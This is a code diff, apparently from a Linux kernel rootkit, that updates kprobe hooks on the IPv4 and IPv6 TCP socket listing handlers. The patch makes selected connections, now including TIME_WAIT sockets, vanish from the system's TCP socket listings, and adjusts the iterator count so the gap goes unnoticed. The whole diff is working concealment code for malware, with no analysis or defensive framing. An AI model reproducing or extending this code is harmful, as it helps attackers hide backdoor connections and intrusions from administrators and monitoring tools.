@@ -1276,11 +1276,26 @@ static int hook_tcp4_seq_show_kp(struct pt_regs *regs)
     struct seq_file *seq = (struct seq_file *)regs->di;
     struct tcp_iter_state *st;
     struct sock *sk = v;
+    bool hide;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
         (unsigned long)v < PAGE_SIZE)
         return 0;
-    if (should_hide_sock(sk)) {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
+    if (unlikely(sk->sk_state == TCP_NEW_SYN_RECV))
+        return 0;
+#else
+    {
+        struct tcp_iter_state *sti = seq->private;
+        if (sti && sti->state == TCP_SEQ_STATE_OPENREQ)
+            return 0;
+    }
+#endif
+    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
+        hide = should_hide_twsk(sk);
+    else
+        hide = should_hide_sock(sk);
+    if (hide) {
         st = seq->private;
         if (st && st->num > 0)
             st->num--;
@@ -1298,11 +1313,26 @@ static int hook_tcp6_seq_show_kp(struct pt_regs *regs)
     struct seq_file *seq = (struct seq_file *)regs->di;
     struct tcp_iter_state *st;
     struct sock *sk = v;
+    bool hide;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
         (unsigned long)v < PAGE_SIZE)
         return 0;
-    if (should_hide_sock(sk)) {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
+    if (unlikely(sk->sk_state == TCP_NEW_SYN_RECV))
+        return 0;
+#else
+    {
+        struct tcp_iter_state *sti = seq->private;
+        if (sti && sti->state == TCP_SEQ_STATE_OPENREQ)
+            return 0;
+    }
+#endif
+    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
+        hide = should_hide_twsk(sk);
+    else
+        hide = should_hide_sock(sk);
+    if (hide) {
         st = seq->private;
         if (st && st->num > 0)
             st->num--;
